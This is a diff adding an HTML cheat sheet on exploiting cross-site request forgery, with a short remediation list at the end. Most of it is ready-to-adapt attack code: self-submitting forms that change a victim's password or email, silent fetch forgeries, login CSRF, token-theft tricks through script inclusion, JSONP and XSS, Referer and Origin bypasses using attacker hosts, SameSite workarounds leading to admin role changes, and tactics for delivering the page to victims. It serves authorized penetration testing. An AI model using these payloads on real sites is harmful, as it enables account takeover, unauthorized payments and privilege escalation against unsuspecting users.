@@ -1,0 +1,264 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Cross-site request forgery — Reference</title>
+<style>
+:root{
+  --bg:#0a0e14; --panel:#0f1620; --panel2:#0c121b; --code:#070b11;
+  --border:#1c2838; --text:#c9d4df; --muted:#7f8c9b; --soft:#9fb0c0;
+  --accent:#2bd4a0; --accent-d:#1f8f5f; --amber:#e0a54a; --blue:#6cb6ff;
+  --sidebar:272px;
+}
+body.light{
+  --bg:#f5f7fa; --panel:#ffffff; --panel2:#eef1f5; --code:#f4f6f9;
+  --border:#d7dde4; --text:#1b232b; --muted:#5a6672; --soft:#36424e;
+  --accent:#0f8f5f; --accent-d:#0f8f5f; --amber:#b5771a; --blue:#1769c0;
+}
+*{box-sizing:border-box}
+html{scroll-behavior:smooth}
+body{margin:0;background:var(--bg);color:var(--text);
+  font:15px/1.6 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;}
+code,pre{font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,"Liberation Mono",monospace}
+a{color:var(--accent);text-decoration:none} a:hover{text-decoration:underline}
+
+#sidebar{position:fixed;top:0;left:0;width:var(--sidebar);height:100vh;overflow-y:auto;
+  background:var(--panel2);border-right:1px solid var(--border);padding:16px 14px 40px;}
+#sidebar .brand{font-weight:700;font-size:16px;color:var(--text);margin:2px 6px}
+#sidebar .brand span{color:var(--accent)}
+#sidebar .tag{display:block;color:var(--muted);font-size:11px;margin:0 6px 12px}
+.toolbar{display:flex;gap:6px;margin:0 2px 10px}
+.toolbar button{flex:1;background:var(--code);border:1px solid var(--border);color:var(--soft);
+  border-radius:8px;padding:7px;font-size:12px;cursor:pointer}
+.toolbar button:hover{color:var(--accent);border-color:var(--accent-d)}
+#filter{width:100%;padding:8px 10px;margin:0 0 10px;border-radius:8px;border:1px solid var(--border);
+  background:var(--code);color:var(--text);font-size:13px;outline:none}
+#filter:focus{border-color:var(--accent-d)}
+.chips{display:flex;flex-wrap:wrap;gap:5px;margin:0 2px 12px}
+.chip{background:var(--code);border:1px solid var(--border);color:var(--muted);border-radius:20px;
+  padding:3px 10px;font-size:11.5px;cursor:pointer;user-select:none}
+.chip:hover{color:var(--text)}
+.chip.on{background:#10251d;color:var(--accent);border-color:var(--accent-d)}
+body.light .chip.on{background:#e3f3ec}
+#nav a{display:block;padding:5px 10px;border-radius:7px;color:var(--soft);font-size:13.5px;border-left:2px solid transparent}
+#nav a.sub{padding-left:22px;font-size:12.5px;color:var(--muted)}
+#nav a:hover{background:var(--panel);text-decoration:none;color:var(--text)}
+#nav a.active{background:#10251d;color:var(--accent);border-left-color:var(--accent)}
+body.light #nav a.active{background:#e3f3ec}
+#nav a.hidden{display:none}
+
+main{margin-left:var(--sidebar);max-width:1000px;padding:34px 48px 120px}
+.hero{border:1px solid var(--border);background:var(--panel);border-radius:14px;padding:22px 24px;margin-bottom:28px}
+.hero h1{margin:0 0 4px;font-size:26px;color:var(--text)}
+.hero .sub{color:var(--accent);font-weight:600;font-size:14px}
+.hero .meta{color:var(--muted);font-size:12.5px;margin-top:6px}
+
+h1:not(.title){font-size:21px;color:var(--text);margin:40px 0 14px;padding-bottom:9px;border-bottom:1px solid var(--border);scroll-margin-top:20px}
+h1:not(.title)::before{content:"";display:inline-block;width:9px;height:18px;background:var(--accent);border-radius:2px;margin-right:11px;vertical-align:-3px}
+h2{font-size:16px;color:var(--text);margin:26px 0 10px;scroll-margin-top:20px}
+h3{font-size:13.5px;color:var(--accent);margin:18px 0 8px;text-transform:uppercase;letter-spacing:.6px}
+strong{color:var(--text)}
+ul,ol{padding-left:22px} li{margin:4px 0}
+
+.codewrap{position:relative;margin:12px 0}
+pre{background:var(--code);border:1px solid var(--border);border-left:3px solid var(--accent-d);
+  border-radius:10px;padding:14px 16px;overflow-x:auto;margin:0;font-size:12.6px;line-height:1.55}
+pre code{color:var(--text);white-space:pre}
+.ln{display:block}
+.c-cmt{color:var(--muted)}
+.lbl-con{color:var(--accent);font-weight:700}
+.lbl-sin{color:var(--amber);font-weight:700}
+.lbl-alt{color:var(--blue);font-weight:700}
+:not(pre)>code{background:var(--panel2);color:var(--accent);padding:2px 6px;border-radius:5px;font-size:12.5px;border:1px solid var(--border)}
+.copy{position:absolute;top:8px;right:8px;background:var(--panel);color:var(--soft);border:1px solid var(--border);
+  border-radius:7px;font-size:11px;padding:4px 9px;cursor:pointer;opacity:.5;transition:.15s}
+.codewrap:hover .copy{opacity:1}
+.copy:hover,.copy.ok{color:var(--accent);border-color:var(--accent-d)}
+
+table{border-collapse:collapse;width:100%;margin:14px 0;font-size:12.5px;display:block;overflow-x:auto}
+th{background:var(--panel2);color:var(--text);text-align:left;padding:8px 10px;border:1px solid var(--border);white-space:nowrap}
+td{padding:7px 10px;border:1px solid var(--border);color:var(--soft);vertical-align:top}
+tr:nth-child(even) td{background:var(--panel2)}
+td code{white-space:nowrap}
+
+blockquote{border-left:4px solid var(--amber);background:var(--panel2);color:var(--text);margin:14px 0;padding:10px 16px;border-radius:0 10px 10px 0}
+blockquote strong{color:var(--amber)}
+
+/* filtro por motor */
+body[class*="eng-"] .ln[data-eng]{display:none}
+body.eng-mysql .ln[data-eng="mysql"],
+body.eng-postgres .ln[data-eng="postgres"],
+body.eng-mssql .ln[data-eng="mssql"],
+body.eng-oracle .ln[data-eng="oracle"],
+body.eng-sqlite .ln[data-eng="sqlite"]{display:block}
+body[class*="eng-"] .ln.blank{display:none}
+
+#top{position:fixed;right:22px;bottom:22px;background:var(--accent);color:#06281d;border:none;width:42px;height:42px;
+  border-radius:50%;font-size:18px;cursor:pointer;display:none;box-shadow:0 6px 18px rgba(0,0,0,.4)}
+#menu{display:none}
+
+@media(max-width:860px){
+  :root{--sidebar:0px}
+  #sidebar{transform:translateX(-100%);transition:.2s;z-index:50;width:260px;box-shadow:0 0 40px rgba(0,0,0,.6)}
+  #sidebar.open{transform:none}
+  main{margin-left:0;padding:70px 20px 100px}
+  #menu{display:block;position:fixed;top:12px;left:12px;z-index:60;background:var(--panel);border:1px solid var(--border);
+    color:var(--text);border-radius:9px;padding:8px 12px;font-size:14px;cursor:pointer}
+}
+</style>
+</head>
+<body>
+<button id="menu">☰ Contents</button>
+<aside id="sidebar">
+  <div class="brand">CS<span>RF</span></div>
+  <span class="tag">CSRF reference · by defence</span>
+  <div class="toolbar">
+    <button id="theme">☀ / ☾ Theme</button>
+  </div>
+  <input id="filter" type="text" placeholder="Filter sections…" autocomplete="off">
+  <nav id="nav"></nav>
+</aside>
+<main>
+  <div class="hero">
+    <h1>Cross-site request forgery — Reference</h1>
+    <div class="sub">Find what tells a real request from a forged one, then what it forgot</div>
+  </div>
+  <div id="content">
+<p>A practical reference for finding and exploiting <strong>cross-site request forgery</strong>: making somebody else's browser send a request to a site where they are signed in. It is organised by the defence you meet. Use only on systems you are authorized to test. <code>TARGET</code> is the vulnerable site and <code>ATTACKER</code> a server you control.</p>
+<h1 id="workflow">Workflow</h1>
+<pre><code><span class="ln">1. Pick a request that changes something: password, email, payment, role, settings.</span><span class="ln">2. Is the session in a cookie? (A token in an Authorization header is not sent by itself.)</span><span class="ln">3. Does the cookie cross sites?  Read SameSite in the Set-Cookie header (next table).</span><span class="ln">4. What else in the request could an outsider not know?  token, current password, Referer check...</span><span class="ln">5. Replay the request without each of those. Whatever survives is your forged request.</span><span class="ln">6. Build the page, open it in a browser where you are signed in, check that the change happened.</span></code></pre>
+<blockquote>
+<p>A forged request is blind: the attacker's page cannot read the answer. Pick actions whose effect you can see or use afterwards.</p>
+</blockquote>
+<h1 id="does-the-cookie-cross">Does the cookie cross?</h1>
+<table>
+<thead><tr><th>Set-Cookie says</th><th>Sent from another site with...</th></tr></thead>
+<tbody>
+<tr><td><code>SameSite=None; Secure</code></td><td>everything: forms, links, images, frames, fetch</td></tr>
+<tr><td>nothing (Chrome treats it as Lax)</td><td>links and redirects (GET, top level). Chrome also sends it with a top-level POST during the first two minutes of the cookie's life</td></tr>
+<tr><td><code>SameSite=Lax</code></td><td>links and redirects only: top-level GET</td></tr>
+<tr><td><code>SameSite=Strict</code></td><td>nothing that starts on another site</td></tr>
+</tbody>
+</table>
+<p>Two sites are the same site when scheme and registrable domain match: <code>app.example.com</code> and <code>blog.example.com</code> are the same site, different origins. Ports do not count. <code>localhost</code> and <code>127.0.0.1</code> are different sites.</p>
+<h1 id="forging-the-request">Forging the request</h1>
+<h2 id="no-defence">No defence: the form that submits itself</h2>
+<pre><code><span class="ln">&lt;form id="f" method="post" action="https://TARGET/account/password"&gt;</span><span class="ln">  &lt;input type="hidden" name="password" value="chosen-by-me"&gt;</span><span class="ln">&lt;/form&gt;</span><span class="ln">&lt;script&gt;document.getElementById('f').submit()&lt;/script&gt;</span></code></pre>
+<p>Quieter, when the cookie is <code>SameSite=None</code>: the victim never leaves your page.</p>
+<pre><code><span class="ln">&lt;iframe name="quiet" style="display:none"&gt;&lt;/iframe&gt;</span><span class="ln">&lt;form id="f" method="post" action="https://TARGET/account/password" target="quiet"&gt;...&lt;/form&gt;</span><span class="ln blank">&nbsp;</span><span class="ln">&lt;script&gt;</span><span class="ln">fetch('https://TARGET/account/password', {method: 'POST', credentials: 'include', mode: 'no-cors',</span><span class="ln">      headers: {'Content-Type': 'application/x-www-form-urlencoded'}, body: 'password=chosen-by-me'});</span><span class="ln">&lt;/script&gt;</span></code></pre>
+<h2 id="get">GET: a link is enough</h2>
+<p>If a GET changes state, anything that loads a URL forges it. Top-level navigation works even with Lax cookies.</p>
+<pre><code><span class="ln">&lt;script&gt;location = 'https://TARGET/contacts/add?user=me'&lt;/script&gt;</span><span class="ln">&lt;meta http-equiv="refresh" content="0;url=https://TARGET/contacts/add?user=me"&gt;</span><span class="ln">&lt;a href="https://TARGET/contacts/add?user=me"&gt;Free pizza&lt;/a&gt;</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># Needs SameSite=None (the request is not a navigation):</span></span><span class="ln">&lt;img src="https://TARGET/contacts/add?user=me"&gt;</span></code></pre>
+<p>Always test whether a POST endpoint also answers to GET, or to a method override:</p>
+<pre><code><span class="ln">GET /account/email?email=me@attacker.example</span><span class="ln">GET /account/email?_method=POST&amp;email=me@attacker.example</span><span class="ln">POST with header X-HTTP-Method-Override: PUT     (not possible from a form)</span></code></pre>
+<h2 id="json">A JSON API</h2>
+<p>A form cannot send <code>Content-Type: application/json</code>, and <code>fetch</code> with that header triggers a preflight that the server has to allow. So test whether the endpoint cares about the header.</p>
+<pre><code><span class="ln"><span class="c-cmt"># text/plain form: the body is name=value, written exactly as given</span></span><span class="ln">&lt;form method="post" enctype="text/plain" action="https://TARGET/api/contacts"&gt;</span><span class="ln">  &lt;input type="hidden" name='{"user":"me","pad":"' value='"}'&gt;</span><span class="ln">&lt;/form&gt;</span><span class="ln"><span class="c-cmt"># body sent:  {"user":"me","pad":"="}</span></span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># The API also takes form-encoded data? Then it is the plain case again.</span></span><span class="ln">user=me</span></code></pre>
+<blockquote>
+<p>If the server insists on <code>application/json</code>, plain CSRF is over. Look for a CORS misconfiguration that lets your origin send the header.</p>
+</blockquote>
+<h2 id="login-csrf">Sign them in to your account</h2>
+<p>The login form is a form too. Forged, it leaves the victim inside <strong>your</strong> account without noticing, and whatever they save there is yours to read: a card, an address, a search history.</p>
+<pre><code><span class="ln">&lt;form id="f" method="post" action="https://TARGET/login"&gt;</span><span class="ln">  &lt;input type="hidden" name="username" value="my-account"&gt;</span><span class="ln">  &lt;input type="hidden" name="password" value="my-password"&gt;</span><span class="ln">&lt;/form&gt;</span><span class="ln">&lt;script&gt;document.getElementById('f').submit()&lt;/script&gt;</span></code></pre>
+<p>No cookie has to cross for this one, so SameSite does not help.</p>
+<h1 id="getting-past-defences">Getting past defences</h1>
+<h2 id="token-flaws">Token flaws</h2>
+<p>One probe per row. Use two accounts of your own.</p>
+<table>
+<thead><tr><th>Try</th><th>If the request still works</th></tr></thead>
+<tbody>
+<tr><td>Remove the token parameter</td><td>The token is only checked when present</td></tr>
+<tr><td>Send an empty token, or any value of the right length</td><td>The token is not checked at all</td></tr>
+<tr><td>Send the token of your other account</td><td>The token is not tied to the session</td></tr>
+<tr><td>Send a token you used an hour ago, or after signing out</td><td>Tokens never expire: one leak lasts for ever</td></tr>
+<tr><td>Change POST to GET</td><td>The check only runs on POST</td></tr>
+<tr><td>Compare tokens across sessions</td><td>Static or predictable (hash of the user name, a timestamp)</td></tr>
+<tr><td>The token is also in a cookie and the two are compared</td><td>Double submit: enough if you can set a cookie for the site</td></tr>
+</tbody>
+</table>
+<pre><code><span class="ln">&lt;!-- not tied to the session: put in a token from your own account --&gt;</span><span class="ln">&lt;form id="f" method="post" action="https://TARGET/house/1/requests/7/approve"&gt;</span><span class="ln">  &lt;input type="hidden" name="csrf" value="A-TOKEN-ISSUED-TO-ME"&gt;</span><span class="ln">&lt;/form&gt;</span></code></pre>
+<h2 id="steal-the-token">The token is good: read it</h2>
+<p>A correct token has to reach the page somehow. Look for a way to get it out.</p>
+<pre><code><span class="ln"><span class="c-cmt"># It is set by a script file: include the file, read the variable (cross-site script inclusion)</span></span><span class="ln">&lt;script src="https://TARGET/account/session.js"&gt;&lt;/script&gt;</span><span class="ln">&lt;script&gt;</span><span class="ln">  f.csrf.value = window.APP.csrf;      // whatever the file defines</span><span class="ln">  f.submit();</span><span class="ln">&lt;/script&gt;</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># It is in a JSONP answer:           &lt;script src="https://TARGET/api/me?callback=grab"&gt;&lt;/script&gt;</span></span><span class="ln"><span class="c-cmt"># CORS lets your origin read pages:  fetch(url, {credentials:'include'}) and parse the form</span></span><span class="ln"><span class="c-cmt"># XSS anywhere on the site:          fetch the form, take the token, post it. Tokens do not stop XSS.</span></span><span class="ln"><span class="c-cmt"># It travels in a URL:               look for it in Referer headers sent to other sites</span></span></code></pre>
+<h2 id="referer">Referer and Origin</h2>
+<p>Find the rule by sending the request yourself with different headers.</p>
+<table>
+<thead><tr><th>The server...</th><th>Bypass</th></tr></thead>
+<tbody>
+<tr><td>accepts a request with no Referer</td><td><code>&lt;meta name="referrer" content="no-referrer"&gt;</code> on your page</td></tr>
+<tr><td>wants the Referer to contain its host</td><td>Put the host in your own URL: <code>https://ATTACKER/x?TARGET</code></td></tr>
+<tr><td>wants it to start with its host</td><td>A host of yours that starts the same: <code>https://TARGET.attacker.example/</code></td></tr>
+<tr><td>wants it to end with its host</td><td><code>https://attacker.example/TARGET</code> or a domain like <code>notTARGET</code></td></tr>
+<tr><td>checks Origin, but not when it is <code>null</code></td><td>Post from a sandboxed frame: <code>&lt;iframe sandbox="allow-scripts allow-forms" srcdoc="..."&gt;</code></td></tr>
+</tbody>
+</table>
+<pre><code><span class="ln">&lt;!-- Browsers send only the origin to other sites. Ask for the full URL with a response header: --&gt;</span><span class="ln">Referrer-Policy: unsafe-url</span><span class="ln blank">&nbsp;</span><span class="ln">&lt;script&gt;</span><span class="ln">  history.pushState('', '', '/?TARGET');      // now this page's address contains the host</span><span class="ln">  document.getElementById('f').submit();</span><span class="ln">&lt;/script&gt;</span></code></pre>
+<h2 id="samesite">SameSite</h2>
+<pre><code><span class="ln"><span class="c-cmt"># Lax: the cookie travels with a top-level GET. Find a GET that does the job.</span></span><span class="ln">&lt;script&gt;location = 'https://TARGET/pay/send?to=me&amp;amount=10'&lt;/script&gt;</span><span class="ln">&lt;script&gt;location = 'https://TARGET/pay/send?_method=POST&amp;to=me&amp;amount=10'&lt;/script&gt;</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># Lax by default (no attribute) in Chrome: a top-level POST works while the cookie is under two</span></span><span class="ln"><span class="c-cmt"># minutes old. Force a fresh one first if the site has a way to renew the session (SSO bounce).</span></span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># Strict: the request must start on the site itself. Look for a page there that sends its</span></span><span class="ln"><span class="c-cmt"># visitor on with a script or a meta refresh, to an address you choose:</span></span><span class="ln">&lt;script&gt;location = 'https://TARGET/done?back=' + encodeURIComponent('/admin/role?user=me&amp;role=admin')&lt;/script&gt;</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># Same site, other origin: a subdomain you control or can script (XSS, takeover) is "the site".</span></span></code></pre>
+<blockquote>
+<p>A redirect made by the server (302) does not count: the browser remembers that the chain began elsewhere and still leaves Strict cookies out. A redirect made by a script on the page starts a new request from the site itself.</p>
+</blockquote>
+<h1 id="delivery">Delivery</h1>
+<pre><code><span class="ln">- A link in a message or an email, shortened if needed.</span><span class="ln">- Stored HTML on the target itself: a comment with an image tag is enough for GET.</span><span class="ln">- A page the victim already visits: ad, forum signature, compromised site.</span><span class="ln">- Hidden frames and zero-size forms keep the victim on your page while the request runs.</span></code></pre>
+<h1 id="remediation">Remediation</h1>
+<ul>
+<li>A token per session (or per request), unpredictable, tied to that session, checked on every</li>
+</ul>
+<p>state-changing request, and refused when missing. Frameworks do this: use theirs.</p>
+<ul>
+<li>Never change state with GET. Do not honour method overrides from the query string.</li>
+<li><code>SameSite=Lax</code> at least for session cookies, <code>Strict</code> where it does not hurt. It is a second</li>
+</ul>
+<p>layer: same-site subdomains and on-site redirects get around it.</p>
+<ul>
+<li>Check <code>Origin</code> (and <code>Sec-Fetch-Site</code>) on unsafe methods, and reject when it is absent or wrong.</li>
+<li>APIs: require <code>Content-Type: application/json</code> and do not accept form encodings.</li>
+<li>Ask for the current password, or a second factor, before changing credentials or paying.</li>
+<li>Protect the login form too.</li>
+<li>Do not hand tokens out through script files or JSONP.</li>
+</ul>
+  </div>
+</main>
+<button id="top" title="Top">↑</button>
+<script>
+const content=document.getElementById('content'), nav=document.getElementById('nav');
+const heads=[...content.querySelectorAll('h1,h2')];
+heads.forEach(h=>{const a=document.createElement('a');a.href='#'+h.id;a.textContent=h.textContent;
+  if(h.tagName==='H2')a.className='sub';a.dataset.id=h.id;nav.appendChild(a);});
+const links=[...nav.querySelectorAll('a')], byId={}; links.forEach(l=>byId[l.dataset.id]=l);
+const io=new IntersectionObserver(es=>es.forEach(e=>{if(e.isIntersecting){
+  links.forEach(l=>l.classList.remove('active'));const l=byId[e.target.id];
+  if(l){l.classList.add('active');l.scrollIntoView({block:'nearest'});}}}),
+  {rootMargin:'-10% 0px -80% 0px'});
+heads.forEach(h=>io.observe(h));
+
+content.querySelectorAll('pre').forEach(pre=>{
+  const w=document.createElement('div');w.className='codewrap';
+  pre.parentNode.insertBefore(w,pre);w.appendChild(pre);
+  const b=document.createElement('button');b.className='copy';b.textContent='copy';
+  b.onclick=()=>{navigator.clipboard.writeText(pre.innerText).then(()=>{
+    b.textContent='copied';b.classList.add('ok');
+    setTimeout(()=>{b.textContent='copy';b.classList.remove('ok');},1200);}).catch(()=>{});};
+  w.appendChild(b);});
+
+const f=document.getElementById('filter');
+f.addEventListener('input',()=>{const q=f.value.trim().toLowerCase();
+  links.forEach(l=>l.classList.toggle('hidden', q && !l.textContent.toLowerCase().includes(q)));});
+
+const KEY='websec-reference-theme';
+try{if(localStorage.getItem(KEY)==='light')document.body.classList.add('light');}catch(_){}
+document.getElementById('theme').onclick=()=>{
+  document.body.classList.toggle('light');
+  try{localStorage.setItem(KEY, document.body.classList.contains('light')?'light':'dark');}catch(_){}
+};
+
+const topBtn=document.getElementById('top');
+addEventListener('scroll',()=>{topBtn.style.display=scrollY>500?'block':'none';});
+topBtn.onclick=()=>scrollTo({top:0,behavior:'smooth'});
+const menu=document.getElementById('menu'), sb=document.getElementById('sidebar');
+menu.onclick=()=>sb.classList.toggle('open');
+nav.addEventListener('click',e=>{if(e.target.tagName==='A')sb.classList.remove('open');});
+</script>
+</body>
+</html>
